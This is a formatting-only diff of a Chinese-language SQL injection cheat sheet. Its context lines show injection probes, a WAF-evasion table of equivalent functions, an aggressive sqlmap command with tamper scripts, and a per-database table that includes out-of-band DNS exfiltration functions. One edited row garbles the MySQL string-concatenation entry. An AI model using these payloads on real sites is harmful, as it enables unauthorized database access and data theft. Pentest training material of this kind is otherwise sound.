@@ -1,4 +1,5 @@
 # SQL 注入实战参考
+
 - SQLMap 自动化利用 → `tools-sqlmap.md`
 - WAF 环境下的绕过技巧 → `web-waf-bypass.md`
 
@@ -21,6 +22,7 @@
 ```
 
 **数字型 vs 字符型判断:**
+
 ```
 ?id=1 AND 1=1      # 正常 → 数字型
 ?id=1' AND '1'='1  # 正常 → 字符型(单引号)
@@ -296,7 +298,7 @@ SLEEP(5) → BENCHMARK(5000000,MD5(1))
 ### 7.3 等价函数速查表
 
 | 原始 | 绕过 |
-|------|------|
+| ------ | ------ |
 | `MID(str,1,1)` | `SUBSTRING(str,1,1)` / `SUBSTR(str,1,1)` / `LEFT(str,1)` |
 | `ASCII('a')` | `ORD('a')` / `UNICODE('a')` |
 | `LIMIT 0,1` | `LIMIT 1 OFFSET 0` |
@@ -341,9 +343,9 @@ sqlmap -r request.txt --batch --level=5 --risk=3 --tamper=space2comment,randomca
 ## 9. 各数据库特征速查
 
 | 特征 | MySQL | MSSQL | PostgreSQL | Oracle |
-|------|-------|-------|------------|--------|
+| ------ | ------- | ------- | ------------ | -------- |
 | 注释 | `--` `#` `/**/` | `--` `/**/` | `--` `/**/` | `--` `/**/` |
-| 字符串连接 | `CONCAT()` / `||` | `+` | `\|\|` | `\|\|` |
+| 字符串连接 | `CONCAT()` / ` | | ` | `+` | `\|\|` | `\|\|` |
 | 版本函数 | `@@version` `VERSION()` | `@@VERSION` | `VERSION()` | `v$version` |
 | 库/用户 | `database()` `user()` | `DB_NAME()` `SYSTEM_USER` | `current_database()` `current_user` | `SYS.DATABASE_NAME` |
 | 元数据表 | `information_schema` | `information_schema` | `information_schema` | `ALL_TABLES` |
@@ -353,7 +355,9 @@ sqlmap -r request.txt --batch --level=5 --risk=3 --tamper=space2comment,randomca
 | DNS带外 | LOAD_FILE | xp_dirtree/xp_subdirs | 需dblink扩展 | UTL_HTTP/UTL_INADDR |
 
 ---
+
 ## 相关参考
+
 - SQLMap 自动化利用 → `tools-sqlmap.md`
 - WAF 环境下的绕过技巧 → `web-waf-bypass.md`
 
